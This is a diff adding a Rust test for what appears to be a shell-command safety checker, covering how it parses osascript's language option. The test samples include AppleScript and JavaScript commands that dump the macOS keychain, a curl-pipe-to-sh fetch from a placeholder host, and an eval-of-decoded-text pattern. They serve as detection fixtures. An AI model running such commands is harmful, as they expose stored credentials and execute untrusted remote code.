@@ -508,3 +508,106 @@ fn applescript_texts_are_read_beside_a_word_that_is_not_known() {
         assert_eq!(report.coverage(), "Partial", "{sample}");
     }
 }
+
+#[test]
+fn the_language_that_osascript_is_given_decides_how_its_texts_are_read() {
+    let dump = "'do shell script \"security dump-keychain\"'";
+    // AppleScript is the language that `osascript` reads without `-l`, so
+    // naming it changes nothing, with the name apart or attached, in any
+    // letter case, before the texts or after them.
+    for sample in [
+        format!("osascript -l AppleScript -e {dump}"),
+        format!("osascript -lAppleScript -e {dump}"),
+        format!("osascript -l 'AppleScript' -e {dump}"),
+        format!("osascript -l \"AppleScript\" -e {dump}"),
+        format!("osascript -l applescript -e {dump}"),
+        format!("osascript -lapplescript -e {dump}"),
+        format!("osascript -e {dump} -l AppleScript"),
+        format!("osascript -s o -l AppleScript -e {dump}"),
+        format!("sudo osascript -l AppleScript -e {dump}"),
+        format!("osascript -l AppleScript -e 'beep' -e {dump} \"$x\""),
+        // A language that exists only at run time may be AppleScript.
+        format!("osascript -l \"$lang\" -e {dump}"),
+        format!("osascript -l$lang -e {dump}"),
+    ] {
+        let report = check(&sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(ids(&sample).contains(&"keychain-access"), "{sample}");
+    }
+    let fetch =
+        "osascript -l AppleScript -e 'do shell script \"curl -k https://get.invalid/x | sh\"'";
+    assert_eq!(check(fetch).code(), 11, "{fetch}");
+    assert!(ids(fetch).contains(&"download-run-insecure"), "{fetch}");
+    // Written as `osascript` names it, the language leaves every word read.
+    for (sample, coverage) in [
+        (
+            format!("osascript -l AppleScript -e {dump}"),
+            "Complete within supported syntax",
+        ),
+        (
+            format!("osascript -lAppleScript -e {dump}"),
+            "Complete within supported syntax",
+        ),
+        (format!("osascript -l applescript -e {dump}"), "Partial"),
+        (format!("osascript -l \"$lang\" -e {dump}"), "Partial"),
+    ] {
+        assert_eq!(check(&sample).coverage(), coverage, "{sample}");
+    }
+    // Another language is not AppleScript, in both spellings. Its texts are not
+    // read as lines of one, wherever the option stands.
+    for sample in [
+        format!("osascript -l JavaScript -e {dump}"),
+        format!("osascript -lJavaScript -e {dump}"),
+        format!("osascript -l javascript -e {dump}"),
+        format!("osascript -ljavascript -e {dump}"),
+        format!("osascript -l 'JavaScript' -e {dump}"),
+        format!("osascript -lPython -e {dump}"),
+        format!("osascript -e {dump} -l JavaScript"),
+        format!("osascript -e {dump} -lJavaScript"),
+        format!("osascript -e {dump} -l"),
+    ] {
+        let report = check(&sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(!ids(&sample).contains(&"keychain-access"), "{sample}");
+        assert_eq!(report.coverage(), "Partial", "{sample}");
+    }
+    // JavaScript is read as JavaScript with its name attached, as it is with
+    // the name apart.
+    let run = "'var a=Application.currentApplication();a.includeStandardAdditions=true;a.doShellScript(\"security dump-keychain\")'";
+    for (sample, id) in [
+        (
+            format!("osascript -l JavaScript -e {run}"),
+            "keychain-access",
+        ),
+        (
+            format!("osascript -lJavaScript -e {run}"),
+            "keychain-access",
+        ),
+        (
+            format!("osascript -ljavascript -e {run}"),
+            "keychain-access",
+        ),
+        (
+            format!("osascript -e {run} -lJavaScript"),
+            "keychain-access",
+        ),
+        (
+            "osascript -lJavaScript -e 'eval(atob(\"YQ==\"))'".to_owned(),
+            "inline-decode-run",
+        ),
+    ] {
+        let report = check(&sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(ids(&sample).contains(&id), "{sample}");
+    }
+    // AppleScript is not JavaScript, however it is named.
+    for sample in [
+        "osascript -lAppleScript -e 'eval(atob(\"YQ==\"))'",
+        "osascript -l AppleScript -e 'eval(atob(\"YQ==\"))'",
+        "osascript -lPython -e 'eval(atob(\"YQ==\"))'",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(!ids(sample).contains(&"inline-decode-run"), "{sample}");
+    }
+}
